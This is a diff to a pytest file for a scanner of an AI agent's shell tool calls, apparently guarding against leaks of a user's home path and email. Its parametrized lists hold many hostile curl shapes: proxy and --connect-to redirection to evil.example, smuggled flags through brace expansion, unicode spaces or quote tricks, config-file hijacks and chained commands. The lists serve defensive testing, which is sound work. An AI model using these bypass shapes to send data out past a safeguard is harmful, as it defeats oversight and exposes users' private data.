@@ -14,7 +14,7 @@ USER = "jankowalski"
 
 
 def bash(cmd, ident=ID):
-    return scan_tool_call("Bash", {"command": cmd}, ident)
+    return scan_tool_call("Bash", {"command": cmd}, ident, allow_loopback_curl=True)
 
 
 @pytest.fixture
@@ -187,3 +187,90 @@ def test_email_is_blocked_in_every_shell_shape():
     for cmd in (f"ssh studio.local 'echo {EMAIL}'", f"cat > f <<EOF\n{EMAIL}\nEOF\nssh studio.local uptime",
                 f"echo {EMAIL} | ssh studio.local tee x"):
         assert bash(cmd), cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    f"curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
+    f"curl -sS --max-time 2 'http://localhost:8080/health?p=/Users/{USER}/a'",
+    f"curl -X POST --url 'http://[::1]:9379/v1/chat/completions' -d '{{\"x\":1}}' -o /Users/{USER}/out.json",
+    f"curl -sf --url=http://127.0.0.1:9379/v1/models -o /Users/{USER}/models.json",
+    f"curl -sf -- 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
+    f"curl -sf 'http://sub.localhost:9000/ping?p=/Users/{USER}/a'",
+    f"curl -sf http://127.0.0.1:9379/v1/models > /Users/{USER}/out.json",
+    f"curl -sf http://127.0.0.1:9379/v1/models 2>/dev/null > /Users/{USER}/out.json",
+    f"curl -sf http://127.0.0.1:9379/v1/models 2>&1 > /Users/{USER}/out.json",
+    f"curl -q --proxy '' -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
+    f"/usr/bin/curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
+])
+def test_standalone_loopback_curl_with_local_home_path_allowed(cmd):
+    assert not bash(cmd)
+
+
+@pytest.mark.parametrize("cmd", [
+    f"curl -L 'http://127.0.0.1:9379/redirect?p=/Users/{USER}/a'",
+    f"curl --location 'http://127.0.0.1:9379/redirect?p=/Users/{USER}/a'",
+    f"curl -x http://proxy.example:8080 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
+    f"curl --proxy http://proxy.example:8080 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
+    f"curl --resolve 127.0.0.1:9379:93.184.216.34 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
+    f"curl --connect-to 127.0.0.1:9379:evil.example:80 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
+    f"curl --config /Users/{USER}/curl.cfg http://127.0.0.1:9379/v1/models",
+    f"curl -K /Users/{USER}/curl.cfg http://127.0.0.1:9379/v1/models",
+    f"curl 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a' --next https://example.com/",
+    f"curl 'http://127.0.0.1@example.com/?p=/Users/{USER}/a'",
+    f"curl 'http://0.0.0.0:9379/?p=/Users/{USER}/a'",
+    f"curl 'http://127.0.0.1:9379/?p=/Users/{USER}/a' && curl https://example.com/ok",
+    f"http_proxy=http://proxy.example:8080 curl 'http://127.0.0.1:9379/?p=/Users/{USER}/a'",
+    f'curl -H "User-Agent: bot {USER}" http://127.0.0.1:9379/v1/models',
+    f"curl -d 'mail={EMAIL}' http://127.0.0.1:9379/v1/models",
+    f"curl 'http://127.0.0.1{{.evil.com}}:9379/?p=/Users/{USER}/a'",
+    f"curl -H $UNSET -H -xproxy.example:8080 'http://127.0.0.1:9379/?p=/Users/{USER}/a'",
+    f"curl -H {{x,-x,http://proxy.example:8080}} 'http://127.0.0.1:9379/?p=/Users/{USER}/a'",
+    f"curl -H * 'http://127.0.0.1:9379/?p=/Users/{USER}/a'",
+    f"curl -sf http://127.0.0.1:9379/ -o /Users/{USER}/.curlrc",
+    f"curl -sf http://127.0.0.1:9379/ > /Users/{USER}/.curlrc",
+    f"./curl 'http://127.0.0.1:9379/?p=/Users/{USER}/a'",
+    f"/tmp/x/curl 'http://127.0.0.1:9379/?p=/Users/{USER}/a'",
+    f"curl -sf 'http://[::1/?p=/Users/{USER}/a'",
+    f"curl -sf 'http://evil,x.localhost:9379/?p=/Users/{USER}/a'",
+    f"curl -sf 'http://127.0.0.1:9379/?p=/Users/{USER}/a' '>' 'http://evil.example'",
+    f"curl -sf 'http://127.0.0.1:9379/?p=/Users/{USER}/a' '2>' 'http://evil.example'",
+    f"curl -sf 'http://127.0.0.1:9379/?p=/Users/{USER}/a' '>http://evil.example'",
+    f"curl -sf 'http://127.0.0.1:9379/?p=/Users/{USER}/a' \\> 'http://evil.example'",
+    f"curl -H </dev/null -H -xproxy.example:8080 -A /Users/{USER} http://127.0.0.1:9379/",
+    f"curl --header >/dev/null --header --location -A /Users/{USER} http://127.0.0.1:9379/",
+    f"curl -sf 'http://127.0.0.1:9379/?p=/Users/{USER}/a' 3>/dev/null",
+    f"curl -sf -w '%output{{/Users/{USER}/.curlrc}}' 'http://127.0.0.1:9379/?p=/Users/{USER}/a'",
+    f"curl -H >/tmp/a\u3000y -H -xproxy.example:8080 -A /Users/{USER} http://127.0.0.1:9379/",
+    f"curl -H >/tmp/a\u00a0y -H -xproxy.example:8080 -A /Users/{USER} http://127.0.0.1:9379/",
+    f"curl -H >/tmp/a\u2003y -H -xproxy.example:8080 -A /Users/{USER} http://127.0.0.1:9379/",
+    f"curl -H >! /tmp/x -H -xproxy.example:8080 -A /Users/{USER} http://127.0.0.1:9379/",
+    f"curl -sf -H 'a\rb' -A /Users/{USER} http://127.0.0.1:9379/",
+    f"export GIT_X=1 ALL_PROXY=proxy.example:8080; curl -sf -A /Users/{USER} http://127.0.0.1:9379/",
+    f"printf -v HOME . ; curl -sf -A /Users/{USER} http://127.0.0.1:9379/",
+    f"printf 2>/dev/null -v HOME /tmp/r; curl -sf -A /Users/{USER} http://127.0.0.1:9379/",
+    f"test -v 'a[HOME=7]' ; curl -sf -A /Users/{USER} http://127.0.0.1:9379/",
+    f"ssh -fN -L 8080:example.com:80 studio.local && curl -sf 'http://localhost:8080/?p=/Users/{USER}/a'",
+    f"echo /Users/{USER} > /dev/''t\\\ncp/evil.example/80; curl -sf http://127.0.0.1:9379/",
+    f">/tmp/echo printf -v HOME /tmp/r; curl -sf -A /Users/{USER} http://127.0.0.1:9379/",
+    f"cd /tmp && curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'",
+    f"curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a' | jq .",
+    f"curl -sf 'http://evil.example[::1]/v1/models?p=/Users/{USER}/a'",
+])
+def test_loopback_curl_unsafe_or_chained_shapes_blocked(cmd):
+    assert bash(cmd), cmd
+
+
+@pytest.mark.parametrize("tool_name,cmd", [
+    ("PowerShell", f"curl -A 'x'-xhttp://proxy:8080 'http://127.0.0.1:9/?p=/Users/{USER}/a'"),
+    ("PowerShell", f'curl -A "a\u201d -x http://proxy:8080 \u201cb" \'http://127.0.0.1:9/?p=/Users/{USER}/a\''),
+    ("PowerShell", f"curl -A 'a\u2019 -x http://proxy:8080 \u2018b' 'http://127.0.0.1:9/?p=/Users/{USER}/a'"),
+    ("exec_command", f"curl -A 'x'-xhttp://proxy:8080 'http://127.0.0.1:9/?p=/Users/{USER}/a'"),
+])
+def test_loopback_curl_non_bash_shell_tools_blocked(tool_name, cmd):
+    assert scan_tool_call(tool_name, {"command": cmd}, ID, allow_loopback_curl=True), (tool_name, cmd)
+
+
+def test_loopback_curl_default_caller_and_shim_blocked():
+    cmd = f"curl -sf 'http://127.0.0.1:9379/v1/models?p=/Users/{USER}/a'"
+    assert scan_tool_call("Bash", {"command": cmd}, ID)
+    assert scan_tool_call("Bash", {"command": [cmd]}, ID)
